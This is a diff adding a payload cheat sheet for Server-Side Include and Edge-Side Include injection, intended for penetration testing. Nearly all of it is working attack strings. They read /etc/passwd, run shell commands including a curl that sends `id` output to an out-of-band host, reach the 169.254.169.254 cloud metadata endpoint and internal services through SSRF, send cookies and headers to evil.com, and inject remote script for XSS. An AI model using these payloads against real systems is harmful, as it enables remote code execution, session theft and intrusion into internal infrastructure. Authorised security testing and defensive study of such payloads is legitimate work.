@@ -1,0 +1,59 @@
+# SSI (Server-Side Includes) & ESI (Edge-Side Includes) Injection
+# SSI: directives in pages served by Apache/nginx SSI, .shtml. ESI: processed by a
+# CDN/reverse proxy (Varnish, Akamai, Fastly, Squid). Authorized targets only.
+
+# ══════════════════════════════════════════════════════════════════════════════
+# SSI — Server-Side Includes
+# ══════════════════════════════════════════════════════════════════════════════
+# Reflected input rendered by an SSI-enabled handler executes directives.
+
+# ── Detection ──────────────────────────────────────────────────────────────────
+<!--#echo var="DATE_LOCAL" -->
+<!--#printenv -->
+# If the date / env prints back → SSI is live.
+
+# ── File read ──────────────────────────────────────────────────────────────────
+<!--#include virtual="/etc/passwd" -->
+<!--#include file="index.html" -->
+
+# ── Command execution ──────────────────────────────────────────────────────────
+<!--#exec cmd="id" -->
+<!--#exec cmd="ls -la" -->
+<!--#exec cmd="curl http://OOB.interactsh.com/`id`" -->
+
+# ── Variables / request info ───────────────────────────────────────────────────
+<!--#echo var="DOCUMENT_NAME" -->
+<!--#echo var="HTTP_USER_AGENT" -->
+<!--#config timefmt="..." -->
+
+# ══════════════════════════════════════════════════════════════════════════════
+# ESI — Edge-Side Includes
+# ══════════════════════════════════════════════════════════════════════════════
+# If a proxy processes ESI and user input is reflected before the edge, you get
+# SSRF, cookie theft, bypasses, sometimes XSS.
+
+# ── Detection (does the edge parse ESI?) ──────────────────────────────────────
+<esi:include src="http://OOB.interactsh.com/"/>
+x=<esi:include src=http://OOB/>
+# A callback = ESI processing (and SSRF).
+
+# ── SSRF / include internal ────────────────────────────────────────────────────
+<esi:include src="http://169.254.169.254/latest/meta-data/"/>
+<esi:include src="http://internal-service/"/>
+
+# ── Cookie / header exfiltration (Akamai-style vars) ──────────────────────────
+<esi:include src="http://evil.com/?cookie=$(HTTP_COOKIE)"/>
+<esi:include src="http://evil.com/?=$(HTTP_X_FORWARDED_FOR)"/>
+
+# ── XSS via ESI (where the edge inlines fetched content unescaped) ────────────
+<esi:include src="http://evil.com/xss.html"/>
+# with xss.html returning  <script>alert(document.domain)</script>
+
+# ── Non-include ESI tags ───────────────────────────────────────────────────────
+<esi:vars>$(HTTP_HOST)</esi:vars>
+<esi:assign name="x" value="..."/>
+
+# ── CONFIRM ───────────────────────────────────────────────────────────────────
+# SSI cmd/include: show command output or file contents in the response.
+# ESI: show the OOB callback (SSRF) or the exfiltrated cookie. Note which layer
+# (origin SSI vs edge ESI) processed it.
